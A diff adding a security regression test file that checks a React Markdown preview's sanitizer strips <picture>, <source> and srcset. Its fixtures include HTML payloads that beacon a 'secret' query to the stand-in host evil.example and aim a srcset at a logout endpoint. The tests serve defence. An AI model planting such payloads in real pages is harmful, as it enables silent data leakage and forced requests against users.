@@ -1,0 +1,120 @@
+import { readdirSync, readFileSync, statSync } from 'node:fs';
+import { join, relative, sep } from 'node:path';
+import { describe, expect, it } from 'vitest';
+import { renderToStaticMarkup } from 'react-dom/server';
+import GrowiMarkdownPreview from '../GrowiMarkdownPreview';
+import { sanitizeSchema } from '../markdownSanitizeSchema';
+import { isLocalImageSrc } from '../imagePolicy';
+import { isChatImageSrc } from '../../AIChat/chatImagePolicy';
+
+// security-review-2026-10-10.md SD-5: `<picture><source srcset>` is an image
+// address the image policy (which reads `<img src>` only) never sees.
+
+const ORIGIN = 'https://rag.example';
+const PICTURE =
+    '<picture><source srcset="https://evil.example/p.png?q=secret" media="(min-width: 1px)"><img alt="x"></picture>';
+
+const render = (markdown: string, allow?: (src: string) => boolean, resolve?: (url: string) => string) =>
+    renderToStaticMarkup(
+        <GrowiMarkdownPreview content={markdown} variant="light" allowImageSrc={allow} resolveAssetUrl={resolve} />,
+    );
+
+describe('the sanitize table', () => {
+    it('has no picture or source, and no element that can carry srcSet', () => {
+        expect(sanitizeSchema.tagNames).not.toContain('picture');
+        expect(sanitizeSchema.tagNames).not.toContain('source');
+        expect(Object.keys(sanitizeSchema.attributes ?? {})).not.toContain('source');
+        const carriers = Object.entries(sanitizeSchema.attributes ?? {}).filter(([, list]) =>
+            (list ?? []).some((entry) => (Array.isArray(entry) ? entry[0] : entry).toLowerCase() === 'srcset'),
+        );
+        expect(carriers).toEqual([]);
+    });
+
+    it('still allows what the documents use', () => {
+        for (const tag of ['img', 'figure', 'figcaption', 'mark', 'small', 'button', 'a', 'table']) {
+            expect(sanitizeSchema.tagNames, tag).toContain(tag);
+        }
+    });
+});
+
+describe.each([
+    ['the chat (isChatImageSrc)', (src: string) => isChatImageSrc(src, ORIGIN)],
+    ['a file preview with a policy (isLocalImageSrc)', (src: string) => isLocalImageSrc(src, ORIGIN)],
+    ['a file preview without a policy', undefined],
+])('%s', (_name, allow) => {
+    it('draws no request for the srcset of a <picture>', () => {
+        const html = render(PICTURE, allow);
+        expect(html).not.toContain('evil.example');
+        expect(html).not.toContain('srcset');
+        expect(html).not.toContain('<source');
+        expect(html).not.toContain('<picture');
+    });
+
+    it('does not take srcset on an <img> or a <source> by itself', () => {
+        const html = render(
+            '<img src="/a.png" srcset="https://evil.example/p.png 2x">\n\n<video><source srcset="https://evil.example/v.png"></video>',
+            allow,
+        );
+        expect(html).not.toContain('evil.example');
+        expect(html).not.toContain('srcset');
+    });
+});
+
+describe('an <img> that was inside <picture>', () => {
+    it('goes through the image policy as an ordinary <img>', () => {
+        const html = render(
+            '<picture><source srcset="/api/auth/logout"><img src="https://evil.example/p.png" alt="x"></picture>',
+            (src) => isChatImageSrc(src, ORIGIN),
+        );
+        expect(html).not.toContain('<img');
+        expect(html).not.toContain('/api/auth/logout');
+        expect(html).toContain('href="https://evil.example/p.png"');
+    });
+
+    it('is still resolved against the file by a file preview', () => {
+        const html = render(
+            '<picture><source srcset="x.webp"><img src="images/a.png" alt="x"></picture>',
+            undefined,
+            (url) => `/resolved/${url}`,
+        );
+        expect(html).toContain('/resolved/images/a.png');
+        expect(html).not.toContain('x.webp');
+    });
+});
+
+// The chat's reply, the tool trace, the sub-agent's report, and the .md and
+// notebook previews all draw Markdown through GrowiMarkdownPreview, so one
+// table covers them. A second renderer would have its own table.
+describe('who draws Markdown', () => {
+    const srcRoot = join(__dirname, '..', '..', '..');
+    const files = (dir: string): string[] =>
+        readdirSync(dir).flatMap((name) => {
+            const path = join(dir, name);
+            if (statSync(path).isDirectory()) return name === '__tests__' ? [] : files(path);
+            return /\.(ts|tsx)$/.test(name) && !/\.test\./.test(name) ? [path] : [];
+        });
+
+    it('keeps the Markdown renderer and the sanitize table in components/Markdown only', () => {
+        const users = files(srcRoot)
+            .filter((path) => /from 'react-markdown'|from 'rehype-raw'|from 'rehype-sanitize'/.test(readFileSync(path, 'utf8')))
+            .map((path) => relative(srcRoot, path).split(sep).join('/'))
+            .sort();
+        // remarkPipeline.ts only imports a type from react-markdown.
+        expect(users).toEqual([
+            'components/Markdown/GrowiMarkdownPreview.tsx',
+            'components/Markdown/markdownSanitizeSchema.ts',
+            'components/Markdown/remarkPipeline.ts',
+        ]);
+    });
+
+    it('is what the chat, the trace, the report and the file previews call', () => {
+        for (const path of [
+            'components/AIChat/AIChat.tsx',
+            'components/AIChat/ToolTraceView.tsx',
+            'components/FileExplorer/Viewers/Code/TextEditor.tsx',
+            'components/FileExplorer/Viewers/Code/IpynbPreview.tsx',
+        ]) {
+            expect(readFileSync(join(srcRoot, path), 'utf8'), path).toContain('<GrowiMarkdownPreview');
+        }
+    });
+});
